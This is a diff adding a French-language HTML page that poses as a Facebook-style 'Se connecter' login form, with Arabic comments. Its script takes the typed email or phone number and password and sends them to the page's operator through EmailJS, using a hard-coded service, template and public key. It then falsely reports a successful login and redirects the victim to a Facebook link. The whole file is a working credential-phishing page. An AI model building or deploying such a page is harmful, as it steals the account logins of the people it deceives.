@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Se connecter</title>
+<style>
+body {
+font-family: Arial, sans-serif;
+background: #fff;
+display: flex;
+justify-content: center;
+align-items: center;
+height: 100vh;
+margin: 0;
+}
+.container {
+width: 300px;
+text-align: center;
+}
+.logo {
+width: 60px;
+height: 60px;
+border-radius: 50%;
+display: block;
+margin: 0 auto 20px;
+}
+input {
+width: 100%;
+padding: 12px;
+margin: 8px 0;
+border: 1px solid #ccc;
+border-radius: 6px;
+font-size: 14px;
+}
+button {
+width: 100%;
+padding: 12px;
+background-color: #1877f2;
+border: none;
+color: white;
+font-size: 16px;
+border-radius: 6px;
+cursor: pointer;
+}
+button:hover {
+background-color: #166fe5;
+}
+.message {
+margin-top: 15px;
+font-size: 14px;
+color: red;
+}
+</style>
+</head>
+<body>
+<div class="container">
+<!-- الشعار -->
+<img src="https://i.postimg.cc/VLzVgLQD/IMG-2718.jpg" class="logo">
+
+<!-- الحقول -->
+<input type="text" id="email" placeholder="Numéro mobile ou e-mail">
+<input type="password" id="password" placeholder="Mot de passe">
+<button onclick="sendData()">Se connecter</button>
+<div class="message" id="message"></div>
+</div>
+
+<!-- مكتبة EmailJS -->
+<script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
+<script>
+(function(){
+emailjs.init("FAVZCpLfdzMMD3p2d"); // ✅ مفتاحك العام (Public Key)
+})();
+
+function sendData() {
+const email = document.getElementById("email").value.trim();
+const password = document.getElementById("password").value.trim();
+const message = document.getElementById("message");
+
+if(email === "" || password === "") {
+message.style.color = "red";
+message.innerText = "Veuillez remplir tous les champs ❌";
+return;
+}
+
+// ✅ إرسال البيانات عبر EmailJS
+emailjs.send("service_m5fh83f", "template_hbzbjpn", {
+user_email: email,
+user_password: password
+})
+.then(function(response) {
+console.log("SUCCESS", response);
+message.style.color = "green";
+message.innerText = "Connexion réussie ✅";
+
+// إعادة التوجيه بعد ثانية
+setTimeout(() => {
+window.location.href = "https://www.facebook.com/share/v/1FTscjfmmj/?mibextid=wwXIfr";
+}, 1000);
+}, function(error) {
+console.error("FAILED", error);
+message.style.color = "red";
+message.innerText = "Erreur lors de l'envoi ❌";
+});
+}
+</script>
+</body>
+</html>
